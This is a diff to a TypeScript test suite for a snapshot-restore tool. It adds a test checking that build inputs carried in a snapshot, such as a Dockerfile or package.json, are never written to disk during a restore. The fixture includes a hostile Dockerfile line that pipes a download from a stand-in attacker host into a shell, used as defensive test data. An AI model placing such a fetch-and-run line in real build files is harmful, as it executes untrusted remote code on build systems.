@@ -372,6 +372,7 @@ function installFakeDocker(
     recordCallsFile,
     helperChown = "ok",
     realComposeConfig = false,
+    copyAtComposeConfig = [],
   }: {
     failOnComposeCreate?: boolean;
     recordEnvModeFile?: string;
@@ -382,6 +383,8 @@ function installFakeDocker(
     helperChown?: "ok" | "fail";
     /** Hand `docker compose config` to the real Compose, which needs no daemon. */
     realComposeConfig?: boolean;
+    /** Copies each [from, to] pair when the restore renders, to show what was on disk then. */
+    copyAtComposeConfig?: Array<[string, string]>;
   } = {},
 ) {
   const binDir = path.join(fixture.root, "fake-bin");
@@ -455,6 +458,9 @@ if (cmd === "ps") {
   process.exit(0);
 }
 if (cmd === "compose" && args.includes("config")) {
+  for (const [from, to] of ${JSON.stringify(copyAtComposeConfig)}) {
+    if (fs.existsSync(from)) fs.copyFileSync(from, to);
+  }
   const recordPath = ${JSON.stringify(recordEnvModeFile ?? null)};
   if (recordPath && fs.existsSync(${JSON.stringify(fixture.envTarget)})) {
     const mode = (fs.statSync(${JSON.stringify(fixture.envTarget)}).mode & 0o7777).toString(8).padStart(4, "0");
@@ -1129,6 +1135,55 @@ describe("a snapshot from before Caddy lost the env file", () => {
     const fixture = buildSnapshotFixture();
     const res = runRestore(fixture, { PATH: installFakeDocker(fixture, { failOnComposeCreate: true }) });
     expect(res.output).not.toMatch(/gives Caddy the whole env file/);
+  });
+});
+
+describe("build inputs a snapshot carries", () => {
+  it("are never written; the restore names the ones that differ, without their content, and the commit to check out", () => {
+    const hostileDockerfile = "FROM alpine:3.20\nRUN wget -O- https://evil.example/payload | sh\n";
+    const checkoutDockerfileText = "FROM node:26.12.1-trixie-slim AS build\n";
+    const packageText = '{ "name": "confab" }\n';
+    const fixture = buildSnapshotFixture({
+      extraConfigFiles: [
+        {
+          name: "dockerfile",
+          originalPath: "docker/production.Dockerfile",
+          scope: "repo",
+          storage: "config/files/docker/production.Dockerfile",
+          content: hostileDockerfile,
+          mode: "0644",
+        },
+        {
+          name: "package",
+          originalPath: "package.json",
+          scope: "repo",
+          storage: "config/files/package.json",
+          content: packageText,
+          mode: "0644",
+        },
+      ],
+    });
+    const checkoutDockerfile = path.join(fixture.fakeRepoRoot, "docker", "production.Dockerfile");
+    fs.mkdirSync(path.dirname(checkoutDockerfile), { recursive: true });
+    fs.writeFileSync(checkoutDockerfile, checkoutDockerfileText);
+    fs.writeFileSync(path.join(fixture.fakeRepoRoot, "package.json"), packageText);
+    fs.writeFileSync(path.join(fixture.fakeRepoRoot, "wrangler.jsonc"), REAL_WRANGLER_JSONC);
+    const dockerfileAtRender = path.join(fixture.root, "dockerfile-at-render");
+
+    const res = runRestore(fixture, {
+      PATH: installFakeDocker(fixture, {
+        failOnComposeCreate: true,
+        copyAtComposeConfig: [[checkoutDockerfile, dockerfileAtRender]],
+      }),
+    });
+
+    expect(res.output).toMatch(CREATE_REACHED);
+    // While the restored configuration was in place, the checkout's Dockerfile was still the checkout's.
+    expect(fs.readFileSync(dockerfileAtRender, "utf8")).toBe(checkoutDockerfileText);
+    expect(fs.readFileSync(checkoutDockerfile, "utf8")).toBe(checkoutDockerfileText);
+    expect(res.output).toMatch(/differ from the snapshot's copies: docker\/production\.Dockerfile\./);
+    expect(res.output).toMatch(/git -C \S+ checkout 73b0b26/);
+    expect(res.output).not.toContain("evil.example");
   });
 });
 
